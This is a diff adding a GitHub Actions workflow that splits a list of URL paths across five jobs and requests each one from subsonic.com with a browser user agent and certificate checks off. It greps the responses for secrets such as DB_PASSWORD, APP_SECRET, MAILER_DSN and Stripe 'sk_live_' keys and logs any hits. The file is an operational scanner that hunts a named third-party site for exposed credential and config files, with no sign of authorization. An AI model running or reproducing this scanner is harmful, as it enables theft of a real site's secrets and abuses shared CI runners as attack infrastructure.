@@ -1,0 +1,121 @@
+name: i14693
+on:
+  workflow_dispatch:
+    inputs:
+      k: {description: k, required: false, default: 'w'}
+jobs:
+  J0:
+    runs-on: ubuntu-latest
+    timeout-minutes: 18
+    steps:
+      - name: precheck
+        run: |
+          set +e
+          echo "IP0=$(curl -s --max-time 12 https://ifconfig.me/ip)"
+          curl -sk -m 15 -A 'Mozilla/5.0' -o /dev/null -w 'PRE=%{http_code} dns=%{time_namelookup} total=%{time_total}\n' https://subsonic.com/robots.txt
+          getent hosts subsonic.com
+      - name: main
+        run: |
+          set +e
+          while IFS= read -r p; do
+            [ -z "$p" ] && continue
+            code=$(curl -sk -m 15 -A 'Mozilla/5.0' -o /tmp/b -w '%{http_code}' "https://subsonic.com$p" 2>/dev/null)
+            sz=$(stat -c%s /tmp/b 2>/dev/null || echo 0)
+            sec=$(grep -Eao -m1 'DB_PASSWORD|APP_SECRET|MAILER_DSN|sk_live_|ws_key|PASSWORD|mailer_' /tmp/b 2>/dev/null)
+            head=$(head -c 80 /tmp/b 2>/dev/null | tr -d '\r\n\000')
+            echo "R|$code|$sz|$p|$sec|$head"
+            sleep 1
+          done < i14693/p0.txt
+          echo "=== J0 DONE ==="
+  J1:
+    runs-on: ubuntu-latest
+    timeout-minutes: 18
+    steps:
+      - name: precheck
+        run: |
+          set +e
+          echo "IP1=$(curl -s --max-time 12 https://ifconfig.me/ip)"
+          curl -sk -m 15 -A 'Mozilla/5.0' -o /dev/null -w 'PRE=%{http_code} dns=%{time_namelookup} total=%{time_total}\n' https://subsonic.com/robots.txt
+          getent hosts subsonic.com
+      - name: main
+        run: |
+          set +e
+          while IFS= read -r p; do
+            [ -z "$p" ] && continue
+            code=$(curl -sk -m 15 -A 'Mozilla/5.0' -o /tmp/b -w '%{http_code}' "https://subsonic.com$p" 2>/dev/null)
+            sz=$(stat -c%s /tmp/b 2>/dev/null || echo 0)
+            sec=$(grep -Eao -m1 'DB_PASSWORD|APP_SECRET|MAILER_DSN|sk_live_|ws_key|PASSWORD|mailer_' /tmp/b 2>/dev/null)
+            head=$(head -c 80 /tmp/b 2>/dev/null | tr -d '\r\n\000')
+            echo "R|$code|$sz|$p|$sec|$head"
+            sleep 1
+          done < i14693/p1.txt
+          echo "=== J1 DONE ==="
+  J2:
+    runs-on: ubuntu-latest
+    timeout-minutes: 18
+    steps:
+      - name: precheck
+        run: |
+          set +e
+          echo "IP2=$(curl -s --max-time 12 https://ifconfig.me/ip)"
+          curl -sk -m 15 -A 'Mozilla/5.0' -o /dev/null -w 'PRE=%{http_code} dns=%{time_namelookup} total=%{time_total}\n' https://subsonic.com/robots.txt
+          getent hosts subsonic.com
+      - name: main
+        run: |
+          set +e
+          while IFS= read -r p; do
+            [ -z "$p" ] && continue
+            code=$(curl -sk -m 15 -A 'Mozilla/5.0' -o /tmp/b -w '%{http_code}' "https://subsonic.com$p" 2>/dev/null)
+            sz=$(stat -c%s /tmp/b 2>/dev/null || echo 0)
+            sec=$(grep -Eao -m1 'DB_PASSWORD|APP_SECRET|MAILER_DSN|sk_live_|ws_key|PASSWORD|mailer_' /tmp/b 2>/dev/null)
+            head=$(head -c 80 /tmp/b 2>/dev/null | tr -d '\r\n\000')
+            echo "R|$code|$sz|$p|$sec|$head"
+            sleep 1
+          done < i14693/p2.txt
+          echo "=== J2 DONE ==="
+  J3:
+    runs-on: ubuntu-latest
+    timeout-minutes: 18
+    steps:
+      - name: precheck
+        run: |
+          set +e
+          echo "IP3=$(curl -s --max-time 12 https://ifconfig.me/ip)"
+          curl -sk -m 15 -A 'Mozilla/5.0' -o /dev/null -w 'PRE=%{http_code} dns=%{time_namelookup} total=%{time_total}\n' https://subsonic.com/robots.txt
+          getent hosts subsonic.com
+      - name: main
+        run: |
+          set +e
+          while IFS= read -r p; do
+            [ -z "$p" ] && continue
+            code=$(curl -sk -m 15 -A 'Mozilla/5.0' -o /tmp/b -w '%{http_code}' "https://subsonic.com$p" 2>/dev/null)
+            sz=$(stat -c%s /tmp/b 2>/dev/null || echo 0)
+            sec=$(grep -Eao -m1 'DB_PASSWORD|APP_SECRET|MAILER_DSN|sk_live_|ws_key|PASSWORD|mailer_' /tmp/b 2>/dev/null)
+            head=$(head -c 80 /tmp/b 2>/dev/null | tr -d '\r\n\000')
+            echo "R|$code|$sz|$p|$sec|$head"
+            sleep 1
+          done < i14693/p3.txt
+          echo "=== J3 DONE ==="
+  J4:
+    runs-on: ubuntu-latest
+    timeout-minutes: 18
+    steps:
+      - name: precheck
+        run: |
+          set +e
+          echo "IP4=$(curl -s --max-time 12 https://ifconfig.me/ip)"
+          curl -sk -m 15 -A 'Mozilla/5.0' -o /dev/null -w 'PRE=%{http_code} dns=%{time_namelookup} total=%{time_total}\n' https://subsonic.com/robots.txt
+          getent hosts subsonic.com
+      - name: main
+        run: |
+          set +e
+          while IFS= read -r p; do
+            [ -z "$p" ] && continue
+            code=$(curl -sk -m 15 -A 'Mozilla/5.0' -o /tmp/b -w '%{http_code}' "https://subsonic.com$p" 2>/dev/null)
+            sz=$(stat -c%s /tmp/b 2>/dev/null || echo 0)
+            sec=$(grep -Eao -m1 'DB_PASSWORD|APP_SECRET|MAILER_DSN|sk_live_|ws_key|PASSWORD|mailer_' /tmp/b 2>/dev/null)
+            head=$(head -c 80 /tmp/b 2>/dev/null | tr -d '\r\n\000')
+            echo "R|$code|$sz|$p|$sec|$head"
+            sleep 1
+          done < i14693/p4.txt
+          echo "=== J4 DONE ==="
